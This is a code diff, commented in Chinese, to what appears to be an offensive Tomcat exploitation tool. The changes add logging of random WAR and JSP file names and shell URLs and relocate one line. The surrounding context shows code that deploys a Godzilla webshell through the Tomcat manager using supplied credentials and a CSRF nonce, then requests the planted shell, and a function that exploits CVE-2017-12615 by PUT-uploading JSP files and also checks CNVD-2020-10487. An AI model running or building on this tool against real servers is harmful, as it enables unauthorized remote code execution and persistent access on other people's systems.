@@ -134,6 +134,7 @@ def generate_war(config):
     random_string = generate_random_string()
     war_file_name = f"{random_string}.war"
     shell_file_name = f"{generate_random_string()}.jsp"
+    logger.info(f"{Fore.CYAN}[*] 生成随机 WAR 文件名: {war_file_name}，随机 JSP 文件名: {shell_file_name}{Style.RESET_ALL}")
 
     try:
         # 创建临时 JSP 文件
@@ -226,6 +227,8 @@ def deploy_godzilla_war(url, username, password, war_file_path, random_string, s
     """
     # 清理 URL，确保格式正确
     url = clean_url(url)
+    shell_url = f"{url}/{random_string}/{shell_file_name}"
+    logger.info(f"{Fore.CYAN}[*] 待部署随机 WAR: {os.path.basename(war_file_path)}，随机 JSP 地址: {shell_url}{Style.RESET_ALL}")
     # 获取 JSESSIONID 和 CSRF_NONCE，用于后续的上传操作
     jsessionid, csrf_nonce, file_field_name, success = get_jsessionid_and_csrf_nonce(url, username, password)
 
@@ -255,7 +258,6 @@ def deploy_godzilla_war(url, username, password, war_file_path, random_string, s
                                          files=files, verify=False, timeout=3)
             # 检查HTTP响应状态
             response.raise_for_status()
-            shell_url = f"{url}/{random_string}/{shell_file_name}"
 
             # 尝试获取Webshell
             shell_response = requests.get(shell_url, cookies=cookies, auth=HTTPBasicAuth(username, password),
@@ -456,6 +458,7 @@ def check_cve_2017_12615_and_cnvd_2020_10487(url, config):
 
         # 清理 URL 确保正确格式
         url = clean_url(url)
+        logger.info(f"{Fore.CYAN}[*] CVE-2017-12615 随机 JSP 文件地址: {url}/{jsp_file_name}{Style.RESET_ALL}")
 
         # 1. 检测CVE-2017-12615漏洞 (PUT方法上传JSP)
         exploit_methods = [
